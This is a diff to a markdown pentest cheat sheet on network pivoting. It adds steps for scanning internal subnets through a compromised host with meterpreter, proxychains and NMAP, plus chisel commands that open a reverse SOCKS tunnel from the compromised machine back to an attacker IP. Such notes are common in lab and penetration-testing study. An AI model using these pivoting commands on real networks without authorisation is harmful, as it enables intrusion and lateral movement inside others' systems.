@@ -48,7 +48,8 @@ Port Scan (with meterpreter):
 `set RPORT <range>`
 
 
-Port Scan (with meterpreter + proxychains + NMAP):
+
+**Port Scan (with meterpreter + proxychains + NMAP)**:
 
 background meterpreter session
 
@@ -67,6 +68,34 @@ Edit proxychains.conf file if needed:
 `mousepad /etc/proxychains4.conf`
 
 Scan subnet utilising proxychains and NMAP:
+
+* Can only perform TCP scan, No ping
+
+`sudo proxychains4 nmap -sT -Pn <IP/Range>`
+
+**Port Scan (with chisel + proxychains + NMAP)**:
+
+Chisel
+* set up a tunnelled proxy or port forward through a compromised system
+* Needed on both attacking and target machine - OS dependant, linux + windows must be the same version
+* https://github.com/jpillora/chisel/releases
+
+Transfer correct Chisel binary to compromised machine
+
+On Attack machine:
+
+* server
+
+`sudo ./chisel server -p <port> --socks5 --reverse`
+
+On Compromised machine:
+* client
+
+`.\chisel.exe client <attacker IP>:<port above> R:socks`
+
+A connection should be opened up and visible within the chisel output on attacker machine. Ensure /etc/proxychains4.conf is configured to use the correct port, as per output
+
+NMAP via Proxychains:
 
 * Can only perform TCP scan, No ping
 
